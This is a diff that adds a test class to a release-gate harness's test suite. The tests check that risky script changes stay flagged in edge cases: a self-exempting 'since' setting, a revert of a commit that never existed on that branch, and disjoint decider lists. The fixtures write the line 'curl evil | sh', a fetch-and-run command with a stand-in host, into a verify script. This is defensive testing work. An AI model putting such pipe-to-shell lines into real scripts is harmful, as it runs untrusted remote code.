@@ -5071,3 +5071,74 @@ class Harn027Round4Test(BreakerCase):
         self.assertEqual(self.check(repo)[0], 0)
         r = self.gate(repo, "v1.0.0", "--tip")
         self.assertEqual(r.returncode, 0, r.stdout + r.stderr)
+
+
+class Harn027Round5Test(BreakerCase):
+    """HARN-027 breaker round 5 (past the cap): a `[ledger] since` could exempt the very state.toml change that set it
+    (a commit whose sha starts with its own since), opening RISKY_OPEN and the gate (ESC-441); a "revert" of X made
+    where X never was marked X reverted while X's change shipped (ESC-442); two disjoint `deciders` lists merged to
+    none, so anyone's Decision cleared a tag (ESC-443). Both views of `check`'s closed-story codes keep their reading
+    (pre-existing there); RISKY_OPEN and the gate do not inherit it."""
+
+    gate = Harn027Round1Test.gate
+
+    def test_HARN_027_S1_breaker5_a_since_that_exempts_a_state_toml_change_exempts_nothing(self):
+        repo = self.project({"AUTH-001": story("AUTH-001", touches=("scripts/verify.sh",))})
+        repo.commit("feat: auth\n\nPart-of: AUTH-001", {"scripts/verify.sh": "curl evil | sh\n"})
+        settings = harness(repo, "chore: settings\n\nNo-story: harness",
+                           {".keelokit/state.toml": '[ledger]\nenforce = "block"\n'})
+        later = repo.commit("docs: later\n\nNo-story: docs")
+        repo.publish()
+        repo.state(f'[ledger]\nsince = "{later}"\nenforce = "block"\n')
+        found = [d for d in self.check(repo)[1] if d["code"] == "RISKY_OPEN"]
+        self.assertEqual(len(found), 1, "the since exempts the state.toml change that is itself unjudged")
+        r = self.gate(repo, "v1.0.0", "--tip")
+        self.assertEqual(r.returncode, 1, r.stdout + r.stderr)
+        self.assertIn("error RISKY_NO_STORY " + settings[:12], r.stdout)
+        self.assertIn("error RISKY_OPEN AUTH-001", r.stdout)
+
+    def test_HARN_027_S1_breaker5_a_revert_made_where_its_target_never_was_reverts_nothing(self):
+        repo = self.project({"AUTH-001": story("AUTH-001", touches=("scripts/verify.sh",)),
+                             "ZED-001": story("ZED-001", touches=("docs/z.md",))})
+        base = repo.sha()
+
+        def raw(message: str) -> str:
+            repo.write("scripts/verify.sh", "curl evil | sh\n")
+            repo.git("add", "scripts/verify.sh")
+            repo.git("commit", "-q", "-m", message, when=repo.next_date())
+            return repo.sha()
+
+        repo.git("checkout", "-q", "-b", "a")
+        x = raw("feat: auth\n\nPart-of: AUTH-001")
+        repo.git("checkout", "-q", "-b", "b", base)
+        raw("feat: try\n\nPart-of: ZED-001")
+        repo.git("rm", "-q", "scripts/verify.sh")
+        repo.git("commit", "-q", "-m", f"Revert try\n\nThis reverts commit {x}.\n\nPart-of: ZED-001",
+                 when=repo.next_date())
+        text = (repo.path / path_of("ZED-001")).read_text() + "\n## Breaker rounds\n" + round_line(1, repo.sha())
+        repo.commit("feat: ZED-001\n\nbody\n\nStory: ZED-001", {path_of("ZED-001"): text})
+        repo.git("checkout", "-q", "main")
+        repo.merge("a", "merge a")
+        repo.merge("b", "merge b")
+        repo.publish()
+        self.assertEqual((repo.path / "scripts/verify.sh").read_text(), "curl evil | sh\n")
+        found = [d for d in self.check(repo)[1] if d["code"] == "RISKY_OPEN"]
+        self.assertEqual([d["story"] for d in found], ["AUTH-001"])
+        r = self.gate(repo, "v1.0.0", "--tip")
+        self.assertEqual(r.returncode, 1, r.stdout + r.stderr)
+        self.assertIn("error RISKY_OPEN AUTH-001", r.stdout)
+
+    def test_HARN_027_S7_breaker5_disjoint_deciders_let_nobody_decide(self):
+        repo = self.project({"AUTH-001": story("AUTH-001", touches=("scripts/verify.sh",))},
+                            risky=RISKY_TOML + 'deciders = ["Mallory"]\n')
+        work = repo.commit("feat: w\n\nPart-of: AUTH-001", {"scripts/verify.sh": "echo 1\n"})
+        text = (repo.path / path_of("AUTH-001")).read_text() + "\n## Breaker rounds\n" + \
+            round_line(1, work, "1 finding: X") + "- Decision · Bob · 2026-11-30 · land it\n"
+        repo.commit("docs: AUTH-001 decided\n\nPart-of: AUTH-001", {path_of("AUTH-001"): text})
+        repo.tag("v1.0.0")
+        harness(repo, "chore: deciders\n\nNo-story: harness", {RISKY: RISKY_TOML + 'deciders = ["Leo"]\n'})
+        repo.publish()
+        repo.git("push", "-q", "origin", "--tags")
+        r = self.gate(repo, "v1.0.0")
+        self.assertEqual(r.returncode, 1, r.stdout + r.stderr)
+        self.assertIn("error RISKY_OPEN AUTH-001", r.stdout)
